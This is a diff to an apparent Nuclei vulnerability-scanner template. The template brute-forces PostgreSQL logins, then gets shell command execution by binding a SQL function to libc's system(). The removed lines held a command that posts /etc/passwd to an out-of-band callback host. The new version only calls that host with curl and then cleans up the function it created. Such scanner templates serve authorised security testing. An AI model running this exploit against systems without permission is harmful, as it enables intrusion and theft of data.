@@ -13,20 +13,35 @@ info:
   metadata:
     verified: true
     max-request: 1
+    vendor: postgresql
+    product: postgresql
     shodan-query: "product:\"PostgreSQL\""
-  tags: postgresql,js,network,rce,vuln
+  tags: postgresql,js,network,rce,intrusive,vuln
+
+variables:
+  pgfn: "nuclei_pg81_{{rand_text_alphanumeric(12)}}"
+
 javascript:
   - pre-condition: |
       isPortOpen(Host,Port);
     code: |
       const postgres = require('nuclei/postgres');
       const client = new postgres.PGClient;
-      const collab = shurl
-      const qry = ["CREATE OR REPLACE FUNCTION system(cstring) RETURNS int AS '/lib/x86_64-linux-gnu/libc.so.6', 'system' LANGUAGE 'c' STRICT;", "SELECT system('curl -X POST -d @/etc/passwd "+ collab +"');"];
-      for (const x of qry){
-        connected =  client.ExecuteQuery(Host, Port, User, Pass, Db, x);
-        Export(connected);
+      const collab = shurl;
+      const fn = Pgfn;
+      const libcPaths = [
+        "/lib/libc.so.6",
+        "/lib/x86_64-linux-gnu/libc.so.6",
+        "/lib64/libc.so.6"
+      ];
+      for (let i = 0; i < libcPaths.length; i++) {
+        const create = "CREATE OR REPLACE FUNCTION " + fn + "(cstring) RETURNS int AS '" + libcPaths[i] + "', 'system' LANGUAGE 'c' STRICT;";
+        client.ExecuteQuery(Host, Port, User, Pass, Db, create);
       }
+      const exec = "SELECT " + fn + "('curl -fsS " + collab + "');";
+      const run = client.ExecuteQuery(Host, Port, User, Pass, Db, exec);
+      client.ExecuteQuery(Host, Port, User, Pass, Db, "DROP FUNCTION IF EXISTS " + fn + "(cstring);");
+      Export(run);
 
     args:
       Host: "{{Host}}"
@@ -35,6 +50,7 @@ javascript:
       Pass: "{{password}}"
       Db: "{{database}}"
       shurl: http://{{interactsh-url}}
+      Pgfn: "{{pgfn}}"
 
     payloads:
       usernames:
@@ -47,8 +63,6 @@ javascript:
     attack: clusterbomb
 
     matchers:
-      - type: regex
-        part: interactsh_request
-        regex:
-          - "root:[x*]:0:0:"
-# digest: 4a0a00473045022029fbee62d4303d955d1fa9063b92868d3820f996a8c1d276739557cce78ead2c0221009627114a35e609d468ab86acd62f7a4e622c4c2c9715fca1a30d5d4db93d0a65:922c64590222798bb761d5b6d8e72950
+      - type: dsl
+        dsl:
+          - 'contains(interactsh_protocol, "http") || contains(interactsh_protocol, "dns")'
